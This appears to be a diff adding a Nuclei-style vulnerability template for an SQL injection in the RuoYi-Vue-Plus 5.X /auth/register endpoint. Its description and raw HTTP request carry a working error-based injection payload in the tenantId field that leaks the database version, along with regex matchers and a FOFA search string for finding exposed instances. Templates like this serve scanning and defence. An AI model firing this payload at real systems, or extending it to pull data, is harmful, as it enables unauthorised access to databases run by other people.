@@ -1,0 +1,53 @@
+id: ruoyi-vue-plus-tenantid-sqli-XVE-2026-50962
+
+info:
+  name: RuoYi-Vue-Plus 5.X tenant_id SQL Injection (XVE-2026-50962, error-based)
+  author: panz
+  severity: critical
+  description: |
+    RuoYi-Vue-Plus 5.X 系列 /auth/register 注册接口的 tenantId 参数存在 SQL 注入。
+    报错注入（extractvalue）：将 tenantId 设为
+      x' AND extractvalue(1,concat(0x7e,(SELECT version()))) AND '1'='1
+    触发 MySQL/MariaDB XPATH 语法报错，错误回显中会携带数据库版本号，证明注入可执行。
+    影响版本: RuoYi-Vue-Plus 5.X。FOFA: body="RuoYi-Vue-Plus后台管理框架"。
+  
+  classification:
+    cwe-id: CWE-89
+  tags: ruoyi,vue-plus,sqli,tenant-id,error-based
+
+http:
+  - raw:
+      - |
+        POST /auth/register HTTP/1.1
+        Host: {{Hostname}}
+        Content-Type: application/json
+        User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/151.0.0.0 Safari/537.36
+
+        {
+          "clientId": "e5cd7e4891bf95d1d19206ce24a7b32e",
+          "grantType": "password",
+          "tenantId": "x' AND extractvalue(1,concat(0x7e,(SELECT version()))) AND '1'='1",
+          "username": "test",
+          "password": "test123"
+        }
+
+    extractors:
+      # 提取报错回显中的数据库版本号作为证据
+      - type: regex
+        name: db_version
+        group: 1
+        regex:
+          - "XPATH syntax error: '~([^']+)'"
+
+    matchers-condition: or
+    matchers:
+      # extractvalue 报错标志即证明 SQL 注入触发
+      - type: word
+        part: body
+        words:
+          - "XPATH syntax error"
+      # 兜底：报错回显中携带 ~ 前缀的版本号（extractvalue concat(0x7e,...) 特征）
+      - type: regex
+        part: body
+        regex:
+          - "XPATH syntax error: '~[0-9.]+"
